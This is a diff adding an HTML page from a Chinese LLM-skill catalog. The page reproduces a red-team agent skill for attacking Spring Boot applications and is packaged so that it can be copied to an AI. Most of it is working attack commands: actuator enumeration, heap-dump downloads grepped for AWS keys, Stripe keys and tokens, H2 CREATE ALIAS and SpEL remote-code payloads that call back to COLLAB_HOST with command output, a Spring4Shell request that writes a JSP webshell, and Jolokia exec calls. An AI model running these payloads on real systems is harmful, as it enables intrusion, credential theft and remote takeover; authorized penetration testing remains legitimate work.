@@ -1,0 +1,187 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Spring Boot specific vulnerabilities — Actuator endpoints (heapdump, env, loggers, mappings, shutdown), Spring Expression Language (SpEL) injection → RCE, H2 console RCE, Jolokia JMX exposure, Spring4Shell (CVE-2022">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-SPRINGBOOT — Spring Boot Specific Vulnerabilities · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-SPRINGBOOT — Spring Boot Specific Vulnerabilities</h1>
+<p class="lede">Hunt Spring Boot specific vulnerabilities — Actuator endpoints (heapdump, env, loggers, mappings, shutdown), Spring Expression Language (SpEL) injection → RCE, H2 console RCE, Jolokia JMX exposure, Spring4Shell (CVE-2022</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-springboot-898009ac45/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-springboot-898009ac45-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-springboot/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-springboot/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target runs Spring Boot — detected via X-Application-Context header, /actuator, Whitelabel Error Page.</li><li>Java stack traces.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Spring Boot indicators
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;x-application-context\|x-content-type&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/nonexistent&quot; | grep -i &quot;Whitelabel Error Page\|Spring Boot\|org.springframework&quot;
+
+# Actuator root (may list available endpoints)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/actuator&quot; | python3 -m json.tool 2&gt;/dev/null
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/actuator/&quot; | python3 -m json.tool 2&gt;/dev/null
+
+# Try common base paths
+for base in &quot;&quot; &quot;/manage&quot; &quot;/management&quot; &quot;/app&quot;; do
+  STATUS=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$TARGET$base/actuator&quot;)
+  [ &quot;$STATUS&quot; = &quot;200&quot; ] &amp;&amp; echo &quot;[+] Actuator at: $TARGET$base/actuator&quot;
+done</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>Spring Boot Actuator <code>/actuator/heapdump</code> exposed = heap dump with all secrets in memory.</p><p><strong>Highest-value findings:</strong></p><ul><li><strong><code>/actuator/heapdump</code></strong> — full JVM heap dump contains plaintext passwords, tokens, DB credentials, private keys stored anywhere in memory</li><li><strong><code>/actuator/env</code></strong> — lists all environment variables and Spring properties including secrets</li><li><strong><code>/actuator/shutdown</code></strong> — POST → shuts down the application (Critical availability impact)</li><li><strong>H2 Console (<code>/h2-console</code>)</strong> — in-memory DB admin UI → SQL query execution → potential RCE via <code>CREATE ALIAS</code> trick</li><li><strong>SpEL injection</strong> — Spring Expression Language in template fields, <code>@Value</code> annotations, SpEL-processed request params → RCE</li><li><strong>Spring4Shell CVE-2022-22965</strong> — Spring Framework &lt; 5.3.18 + Tomcat → RCE via data binding</li></ul><hr><h4>Phase 1 — Fingerprint Spring Boot</h4><pre><code class="language-bash"># Spring Boot indicators
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;x-application-context\|x-content-type&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/nonexistent&quot; | grep -i &quot;Whitelabel Error Page\|Spring Boot\|org.springframework&quot;
+
+# Actuator root (may list available endpoints)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/actuator&quot; | python3 -m json.tool 2&gt;/dev/null
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/actuator/&quot; | python3 -m json.tool 2&gt;/dev/null
+
+# Try common base paths
+for base in &quot;&quot; &quot;/manage&quot; &quot;/management&quot; &quot;/app&quot;; do
+  STATUS=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; &quot;https://$TARGET$base/actuator&quot;)
+  [ &quot;$STATUS&quot; = &quot;200&quot; ] &amp;&amp; echo &quot;[+] Actuator at: $TARGET$base/actuator&quot;
+done</code></pre><hr><h4>Phase 2 — Actuator Endpoint Enumeration</h4><pre><code class="language-bash">BASE=&quot;https://$TARGET/actuator&quot;
+
+# High-impact endpoints
+ENDPOINTS=(&quot;env&quot; &quot;heapdump&quot; &quot;threaddump&quot; &quot;mappings&quot; &quot;beans&quot; &quot;metrics&quot;
+           &quot;loggers&quot; &quot;info&quot; &quot;health&quot; &quot;configprops&quot; &quot;shutdown&quot; &quot;trace&quot;
+           &quot;httptrace&quot; &quot;auditevents&quot; &quot;sessions&quot; &quot;scheduledtasks&quot; &quot;caches&quot;
+           &quot;flyway&quot; &quot;liquibase&quot; &quot;refresh&quot; &quot;restart&quot;)
+
+for EP in &quot;${ENDPOINTS[@]}&quot;; do
+  # Don&#x27;t trust HTTP 200 alone — Spring returns 200 with a Whitelabel/login
+  # page for many paths. Require actuator-shaped JSON (or a heapdump body)
+  # before calling it EXPOSED.
+  BODY=$(curl --max-time 30 --connect-timeout 10 -s -H &quot;Accept: application/json&quot; &quot;$BASE/$EP&quot;)
+  CT=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{content_type}&quot; -H &quot;Accept: application/json&quot; &quot;$BASE/$EP&quot;)
+  if echo &quot;$CT&quot; | grep -qi &quot;json&quot; &amp;&amp; ! echo &quot;$BODY&quot; | grep -qi &quot;Whitelabel Error Page\|&lt;html&quot;; then
+    echo &quot;[+] EXPOSED: $BASE/$EP&quot;
+  fi
+done
+
+# Get environment variables (passwords, API keys)
+curl --max-time 30 --connect-timeout 10 -s &quot;$BASE/env&quot; | python3 -m json.tool 2&gt;/dev/null | grep -i &quot;password\|secret\|key\|token\|credential&quot; | head -20
+
+# Get all endpoint mappings (full API surface)
+curl --max-time 30 --connect-timeout 10 -s &quot;$BASE/mappings&quot; | python3 -m json.tool 2&gt;/dev/null | grep -Po &#x27;&quot;pattern&quot;:&quot;\K[^&quot;]+&#x27; | sort
+
+# Get Spring beans (lists all registered beans, reveals internal architecture)
+curl --max-time 30 --connect-timeout 10 -s &quot;$BASE/beans&quot; | python3 -m json.tool 2&gt;/dev/null | head -100</code></pre><hr><h4>Phase 3 — Heap Dump Analysis</h4><pre><code class="language-bash"># Download heap dump (can be large — 100MB+)
+curl --max-time 30 --connect-timeout 10 -s &quot;$BASE/heapdump&quot; -o /tmp/heapdump.hprof
+ls -lh /tmp/heapdump.hprof
+
+# Quick grep for secrets in heap dump (binary file — use strings)
+strings /tmp/heapdump.hprof | grep -iE &quot;(password|secret|apikey|api_key|token|bearer|private_key)&quot; | \
+  grep -v &quot;^[a-z_]&quot; | sort -u | head -50
+
+# More targeted extraction
+strings /tmp/heapdump.hprof | grep -Po &quot;(?:password|passwd|pwd)\s*[=:]\s*\S+&quot; | sort -u | head -20
+strings /tmp/heapdump.hprof | grep -Eo &quot;AKIA[A-Z0-9]{16}&quot; | sort -u        # AWS keys
+strings /tmp/heapdump.hprof | grep -Eo &quot;sk_live_[A-Za-z0-9]+&quot; | sort -u     # Stripe keys
+strings /tmp/heapdump.hprof | grep -Eo &quot;Bearer [A-Za-z0-9._-]+&quot; | sort -u   # Bearer tokens
+
+# Use Eclipse Memory Analyzer (MAT) for deep analysis
+# https://www.eclipse.org/mat/</code></pre><hr><h4>Phase 4 — H2 Console RCE</h4><pre><code class="language-bash"># H2 console detection
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/h2-console&quot; | grep -i &quot;H2 Console\|H2 Database&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/h2&quot; | grep -i &quot;H2 Console&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/console&quot; | grep -i &quot;H2&quot;
+
+# Default credentials: sa / (empty password)
+# JDBC URL: jdbc:h2:mem:testdb
+
+# If accessible, RCE via CREATE ALIAS:
+# SQL to execute:
+# CREATE ALIAS EXEC AS $$ String exec(String cmd) throws Exception {
+#   Runtime rt = Runtime.getRuntime();
+#   String[] commands = {&quot;sh&quot;,&quot;-c&quot;,cmd};
+#   Process proc = rt.exec(commands);
+#   return new String(proc.getInputStream().readAllBytes());
+# } $$;
+# CALL EXEC(&#x27;id&#x27;);</code></pre><hr><h4>Phase 5 — SpEL Injection</h4><pre><code class="language-bash"># Spring Expression Language injection in user-controlled fields
+# Test: ${7*7} or #{7*7} → if the response reflects 49, SpEL is being evaluated
+
+# Common injection points:
+# - Email template fields: &quot;Hello ${name}&quot;
+# - Custom annotation @Value(&quot;${user.input}&quot;)
+# - Spring Security expressions
+# - Spring WebFlow
+
+# Basic SpEL test
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/user/name&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;: &quot;#{7*7}&quot;}&#x27;
+# If returns 49 → SpEL injection confirmed
+
+# RCE payload — note: exec() returns a Process, not a String, so a bare
+# exec(&quot;id&quot;) produces NO visible output. Confirm via an OOB curl callback
+# (the spawned curl makes the network request even though nothing is reflected):
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/api/user/name&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;: &quot;#{T(java.lang.Runtime).getRuntime().exec(new String[]{\&quot;sh\&quot;,\&quot;-c\&quot;,\&quot;curl COLLAB_HOST/spel-$(id|base64)\&quot;})}&quot;}&#x27;
+
+# CVE-2022-22963 — Spring Cloud Function SpEL
+curl --max-time 30 --connect-timeout 10 -s -X POST &quot;https://$TARGET/functionRouter&quot; \
+  -H &quot;spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec(\&quot;curl COLLAB_HOST/spel-rce\&quot;)&quot; \
+  -d &quot;test&quot;</code></pre><hr><h4>Phase 6 — Spring4Shell (CVE-2022-22965)</h4><pre><code class="language-bash"># Affects: Spring Framework &lt; 5.3.18 and &lt; 5.2.20 (and all older branches);
+# fixed in 5.3.18 / 5.2.20. Requires JDK 9+ and WAR-on-Tomcat deployment.
+# Requires: Java 9+, Tomcat as WAR deployment
+
+# Detection: does the app accept class.* parameters?
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/user&quot; \
+  -d &quot;class.module.classLoader.URLs[0]=jar:http://COLLAB_HOST/test.jar!/&quot;
+# Check COLLAB for HTTP callback
+
+# Exploitation: write webshell via class loader
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/login&quot; \
+  --data-raw &quot;username=test&amp;password=test&amp;class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di+if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B+java.io.InputStream+in+%3D+Runtime.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B+int+a+%3D+-1%3B+byte%5B%5D+b+%3D+new+byte%5B2048%5D%3B+while((a%3Din.read(b))!%3D-1)%7B+out.println(new+String(b))%3B+%7D+%7D+%25%7Bsuffix%7Di&amp;class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&amp;class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps%2FROOT&amp;class.module.classLoader.resources.context.parent.pipeline.first.prefix=shell&amp;class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat=&quot;</code></pre><hr><h4>Phase 7 — Jolokia JMX Exposure</h4><pre><code class="language-bash"># Jolokia provides HTTP access to JMX MBeans
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/jolokia&quot; | python3 -m json.tool 2&gt;/dev/null | head -20
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/actuator/jolokia&quot; | python3 -m json.tool 2&gt;/dev/null | head -20
+
+# List all MBeans
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/jolokia/list&quot; | python3 -m json.tool 2&gt;/dev/null | grep -i &quot;type\|operation&quot; | head -30
+
+# Read system properties via Jolokia (may expose credentials)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/jolokia/read/java.lang:type=Runtime/SystemProperties&quot; | \
+  python3 -m json.tool 2&gt;/dev/null | grep -i &quot;password\|secret\|key&quot;
+
+# Exec MBean operations (potential RCE via MLet)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/tmp/evil&quot;</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Spring Boot finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left"><code>/actuator/heapdump</code></td><td style="text-align:left">Extract DB passwords, API keys from memory</td><td style="text-align:left">Critical credential exfil</td></tr><tr><td style="text-align:left"><code>/actuator/env</code></td><td style="text-align:left">Read all env vars including secrets</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left">H2 console accessible</td><td style="text-align:left">CREATE ALIAS → RCE</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">SpEL injection</td><td style="text-align:left"><code>T(Runtime).exec()</code> → OS command</td><td style="text-align:left">Critical RCE</td></tr><tr><td style="text-align:left">Spring4Shell</td><td style="text-align:left">Write webshell → RCE</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left">Jolokia + MLet</td><td style="text-align:left">Remote code via MBean</td><td style="text-align:left">Critical RCE</td></tr></tbody></table></div><hr><h4>Pitfalls</h4><ul><li><strong>Actuator endpoints without sensitive data</strong> — <code>/actuator/health</code> or <code>/actuator/info</code> are intentionally public. Need <code>/actuator/env</code>, <code>/actuator/heapdump</code>, or <code>/actuator/mappings</code>.</li><li><strong>/actuator/env with sanitized values</strong> — Spring Boot 2.x+ sanitizes env values by default. Need unsanitized secrets.</li><li><strong>/actuator/heapdump download</strong> — heapdump analysis requires Eclipse MAT or similar. The finding is the dump is accessible, not what it contains (prove with actual extracted secrets).</li><li><strong>/actuator/loggers modification</strong> — changing log level to DEBUG can leak sensitive data. Demonstrate the leaked data.</li><li><strong>Spring Boot version without CVE</strong> — version disclosure is informational unless paired with a CVE affecting that specific version.</li></ul><hr><h4>Verification</h4><p>✅ Heap dump: strings command extracts readable passwords/tokens from .hprof file ✅ Actuator/env: secrets visible in JSON response ✅ SpEL: arithmetic expression evaluates (7*7=49) or OOB callback received ✅ H2 console: SQL executed, <code>id</code> output returned</p><p><strong>Severity:</strong></p><ul><li>Heapdump with credentials: Critical</li><li>SpEL RCE: Critical</li><li>H2 console RCE: Critical</li><li>Actuator env (passwords exposed): High</li><li>Mappings disclosure only: Low-Medium</li></ul><hr></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-springboot">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-springboot</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9bf853bae2159014564bca309bc5a0d95a460257ddf973dc6fa3e6c1581425f4</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
